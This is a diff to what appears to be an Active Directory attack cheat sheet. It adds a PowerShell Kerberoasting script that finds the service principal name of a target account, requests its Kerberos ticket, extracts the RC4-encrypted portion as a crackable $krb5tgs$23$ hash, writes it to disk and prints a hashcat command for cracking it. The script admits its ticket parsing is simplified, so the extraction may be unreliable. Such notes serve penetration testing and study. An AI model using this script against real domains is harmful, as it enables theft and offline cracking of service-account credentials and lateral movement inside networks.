@@ -133,6 +133,83 @@ get-kerberoastable-user-info.ps1
 Get-Content C:\temp\KerberoastingVulnerableAccounts.csv
 ```  
 
+>living of the land with Powershell to extract the hash for user containing SPN:
+
+```powershell
+Add-Type -AssemblyName System.IdentityModel
+
+$targetUser = "SCCMSQLAdmin"
+$outputFile = "C:\temp\kerberoastable_user.txt"
+
+# Get SPN
+$searcher = [adsisearcher]"(&(samAccountName=$targetUser)(servicePrincipalName=*))"
+$user = $searcher.FindOne()
+
+if ($user) {
+    $spn = $user.Properties.serviceprincipalname[0]
+    $samAccountName = $user.Properties.samaccountname[0]
+    
+    # Extract domain from DN
+    $dn = $user.Properties.distinguishedname[0]
+    $domain = ($dn -replace '^.*?,DC=' -replace ',DC=','.').ToUpper()
+    
+    Write-Host "[+] User: $samAccountName" -ForegroundColor Green
+    Write-Host "[+] Domain: $domain" -ForegroundColor Green
+    Write-Host "[+] SPN: $spn" -ForegroundColor Green
+    Write-Host "[*] Requesting ticket..." -ForegroundColor Cyan
+    
+    # Request ticket
+    $ticket = New-Object System.IdentityModel.Tokens.KerberosRequestorSecurityToken -ArgumentList $spn
+    $ticketBytes = $ticket.GetRequest()
+    
+    # Convert to hex string
+    $ticketHex = -join ($ticketBytes | ForEach-Object { $_.ToString('X2') })
+    
+    # Parse the ticket structure to extract checksum and encrypted data
+    # The ticket structure in hex needs to be parsed for etype 23 (RC4)
+    
+    # Look for the encryption type and encrypted data
+    # For RC4-HMAC (etype 23), we need to find the encrypted part
+    
+    # Simple approach: Find the encrypted ticket portion
+    # The checksum is typically 32 hex chars (16 bytes)
+    # The rest is the encrypted data
+    
+    # Extract checksum (first 32 hex chars after the ticket header)
+    # This is a simplified extraction - real parsing is more complex
+    
+    if ($ticketHex.Length -gt 64) {
+        # Find the position after the initial headers
+        # For etype 23, look for "A382" which indicates the encrypted part
+        $encPos = $ticketHex.IndexOf("A382")
+        
+        if ($encPos -gt 0) {
+            # Extract after the length encoding
+            $remaining = $ticketHex.Substring($encPos + 8)
+            
+            # First 32 chars are checksum
+            $checksum = $remaining.Substring(0, 32)
+            # Rest is encrypted data
+            $encData = $remaining.Substring(32)
+            
+            # Build proper hash
+            $hash = "`$krb5tgs`$23`$*$samAccountName`$$domain`$$spn*`$$checksum`$$encData"
+            
+            # Save
+            $hash | Out-File -FilePath $outputFile -Encoding ASCII -NoNewline
+            
+            Write-Host "[+] Hash saved to: $outputFile" -ForegroundColor Green
+            Write-Host "[*] Crack with: hash cat -m 13100 $outputFile wordlist.txt" -ForegroundColor Cyan
+        } else {
+            Write-Host "[-] Could not parse ticket structure" -ForegroundColor Red
+            Write-Host "[!] User:$targetUser" -ForegroundColor Yellow
+        }
+    }
+} else {
+    Write-Host "[-] User not found" -ForegroundColor Red
+}
+```  
+
 ----  
 
 ## 5. High Value Computes  
